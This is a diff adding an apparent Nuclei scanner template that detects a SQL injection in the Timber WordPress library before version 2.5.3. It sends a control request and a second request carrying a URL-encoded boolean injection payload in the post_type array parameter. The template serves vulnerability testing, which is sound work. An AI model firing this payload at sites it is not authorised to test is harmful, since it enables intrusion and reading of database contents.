@@ -1,0 +1,55 @@
+id: ghsa-mr6h-x8mx-qr45
+
+info:
+  name: Timber < 2.5.3 - SQL Injection in Timber::get_post_by() via post_type array
+  author: oneday
+  severity: medium
+  description: |
+    Timber 2.x before 2.5.3 escapes the post_type array into $post_type, but then
+    implodes the raw $args['post_type'] into the SQL IN() list of the title lookup
+    in Timber::get_post_by(). When a theme or plugin forwards request data to
+    post_type (for example $_GET['type']), PHP's array syntax lets an attacker
+    break out of the string literal and inject a boolean expression into the
+    SELECT. The lookup becomes a blind SQL injection oracle that can read any
+    table the WordPress database user can read.
+  reference:
+    - https://github.com/timber/timber/security/advisories/GHSA-mr6h-x8mx-qr45
+    - https://github.com/timber/timber/commit/2d109245f610bc13e0f93e23ea130dd70ba8d349
+  classification:
+    cwe-id: CWE-89
+    cvss-metrics: CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:N/A:L
+    cvss-score: 6.5
+  metadata:
+    vendor: Timber
+    product: Timber
+    verified: true
+  tags: cve,oneday,sqli,timber,wordpress
+
+variables:
+  # The lab harness endpoint. Override with -var route=... for another site that
+  # forwards a request parameter to Timber::get_post_by()'s post_type argument.
+  route: "/?rest_route=/oneday/v1/find"
+  title: "OneDayNoSuchTitle-{{randstr}}"
+
+http:
+  - raw:
+      # Control: a post_type array of a plain, valid post type. The title does not
+      # exist, so the lookup must report "found":false.
+      - |
+        GET {{route}}&title={{title}}&type%5B%5D=page HTTP/1.1
+        Host: {{Hostname}}
+      # Injection: page') OR ('1'='1 becomes post_type IN ('page') OR ('1'='1')
+      # in Timber 2.x before 2.5.3, so the lookup returns a post although no post
+      # has the requested title.
+      - |
+        GET {{route}}&title={{title}}&type%5B%5D=page%27%29%20OR%20%28%271%27%3D%271 HTTP/1.1
+        Host: {{Hostname}}
+    req-condition: true
+    matchers-condition: and
+    matchers:
+      - type: status
+        status:
+          - 200
+      - type: dsl
+        dsl:
+          - 'contains(body_1, "\"found\":false") && contains(body_2, "\"found\":true") && !contains(body_2, "OneDayNoSuchTitle")'
